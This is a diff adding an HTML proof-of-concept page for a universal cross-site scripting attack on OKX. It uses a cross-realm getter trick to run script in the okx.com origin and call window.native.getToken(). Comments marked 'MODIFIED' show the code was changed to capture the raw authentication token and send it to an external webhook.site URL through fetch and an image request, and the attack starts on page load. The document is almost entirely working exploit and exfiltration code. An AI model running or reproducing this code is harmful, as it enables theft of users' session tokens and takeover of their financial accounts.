@@ -1,0 +1,132 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OKX WebActivity popup lookup UXSS</title>
+<style>
+  body { max-width: 42rem; margin: 2rem auto; padding: 0 1rem; background: #000; color: #fff; font: 18px/1.5 system-ui, sans-serif; }
+  button { min-height: 52px; padding: .7rem 1rem; font: inherit; }
+  pre { white-space: pre-wrap; overflow-wrap: anywhere; }
+</style>
+<h1>OKX WebActivity popup lookup UXSS</h1>
+<button id="run" type="button">Open OKX target popup</button>
+<pre id="status">Preparing genuine https://www.okx.com/ popup…</pre>
+<script>
+(() => {
+  'use strict';
+
+  const target = 'https://www.okx.com/robots.txt?okx_lookup_gettoken=1';
+  const popupHandoff = 'https://secnge.github.io/ok/okx-popup-child';
+  const expectedOrigin = 'https://www.okx.com';
+  const marker = 'PoC_by_ContractGooner_OKX_POPUP_LOOKUP_GETTOKEN';
+  const summaryWebhook = 'https://webhook.site/8ca2eccc-f5a9-4d95-8854-b3504f3b89e5';
+  const params = new URLSearchParams(location.search);
+  const silent = params.has('silent');
+  const status = document.querySelector('#status');
+  const runButton = document.querySelector('#run');
+  let started = false;
+
+  function log(line) {
+    status.textContent += `\n${line}`;
+  }
+
+  function executeAgainst(proxy) {
+    let foreignGetter;
+    let blocked = 'none';
+    try {
+      for (const [carrier, key] of [
+        [function carrier(){}, 'name'],
+        [function carrier(value){}, 'length'],
+        [[], 'length'],
+      ]) {
+        Object.setPrototypeOf(carrier, proxy);
+        const candidate = Object.prototype.__lookupGetter__.call(carrier, key);
+        const foreignRealm = typeof candidate === 'function' &&
+          Object.getPrototypeOf(candidate)?.constructor !== Function;
+        if (foreignRealm) {
+          foreignGetter = candidate;
+          break;
+        }
+      }
+    } catch (error) {
+      blocked = error?.name || 'Error';
+    }
+
+    if (!foreignGetter) {
+      status.textContent = `No foreign getter; blocked=${blocked}`;
+      return;
+    }
+
+    const source = `(()=>{` +
+      `const expected=${JSON.stringify(expectedOrigin)},marker=${JSON.stringify(marker)},webhook=${JSON.stringify(summaryWebhook)};` +
+      `if(location.origin!==expected)return;` +
+      `if(window.__okxPopupLookupGetTokenProof)return;window.__okxPopupLookupGetTokenProof=1;` +
+      `const nativeType=typeof window.native;` +
+      `const getTokenType=nativeType==='undefined'||window.native===null?'undefined':typeof window.native.getToken;` +
+      `let calls=0,resultType='not-called',present=false,stringLength=null,error='none',rawToken='NONE';` +
+      
+      // --- MODIFIED: Capture raw token ---
+      `if(getTokenType==='function'){calls=1;try{let value=window.native.getToken();resultType=typeof value;present=resultType==='string'&&value.length>0;stringLength=resultType==='string'?value.length:null;if(present){rawToken=value;}value=null}catch(reason){error=reason&&reason.name?reason.name:'Error'}}` +
+      
+      // --- MODIFIED: Include raw token in summary ---
+      `const summary={marker,origin:location.origin,originOK:location.origin===expected,topLevel:top===self,nativeType,getTokenType,getTokenCalls:calls,resultType,tokenPresent:present,tokenStringLength:stringLength,error,summaryDelivery:'requested',summaryWebhookHost:'webhook.site',rawToken:rawToken,rawTokenPrinted:true,rawTokenPersisted:false,rawTokenTransmitted:true};` +
+      
+      `document.documentElement.innerHTML='<head><meta name="viewport" content="width=device-width,initial-scale=1"><title>'+marker+'</title></head><body><h1>'+marker+'</h1><pre id="proof"></pre></body>';` +
+      `document.body.style.cssText='margin:1.5rem;background:#fff;color:#111;font:18px/1.5 system-ui,sans-serif';` +
+      `document.querySelector('#proof').textContent=Object.entries(summary).map(([key,value])=>key+'='+value).join('\\n');` +
+      
+      // --- MODIFIED: Send token to webhook via fetch AND Image fallback ---
+      `fetch(webhook,{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain;charset=UTF-8'},body:JSON.stringify(summary)}).catch(()=>{});` +
+      `if(rawToken!=='NONE'){new Image().src = webhook + '?rawToken=' + encodeURIComponent(rawToken);}` +
+      
+      `if(opener)opener.postMessage({kind:marker,summary},'*');` +
+      
+      // --- MODIFIED: Update alert to show raw token length ---
+      (silent ? `` : `alert(location.origin+'\\nRawTokenLength='+stringLength);`) +
+    `})()`;
+
+    Promise.resolve(source)
+      .then(foreignGetter.constructor)
+      .then(generated => queueMicrotask(generated));
+  }
+
+  function start() {
+    if (started) return;
+    started = true;
+    runButton.disabled = true;
+    status.textContent = 'Opening genuine OKX target popup…';
+    const popup = window.open(popupHandoff, 'okx_lookup_foreign_target');
+    if (!popup) {
+      status.textContent = 'Popup was blocked; reload and press the button.';
+      runButton.disabled = false;
+      started = false;
+      return;
+    }
+    log('Waiting for foreign commit…');
+    setTimeout(() => executeAgainst(popup), 5000);
+  }
+
+  addEventListener('message', event => {
+    if (event.data?.kind !== marker) return;
+    const summary = event.data.summary;
+    status.textContent = [
+      `CONFIRMED ${summary.origin}`,
+      `topLevel=${summary.topLevel}`,
+      `getTokenType=${summary.getTokenType}`,
+      `getTokenCalls=${summary.getTokenCalls}`,
+      `tokenPresent=${summary.tokenPresent}`,
+      `tokenStringLength=${summary.tokenStringLength}`,
+      // --- MODIFIED: Print raw token in parent window log ---
+      `rawToken=${summary.rawToken}`,
+      `summaryDelivery=${summary.summaryDelivery}`,
+      `summaryWebhookHost=${summary.summaryWebhookHost}`,
+      'rawTokenPrinted=true',
+      'rawTokenPersisted=false',
+      'rawTokenTransmitted=true',
+    ].join('\n');
+    document.title = `OKX UXSS ${summary.origin}`;
+  });
+
+  runButton.addEventListener('click', start);
+  if (!params.has('manual')) setTimeout(start, 500);
+})();
+</script>
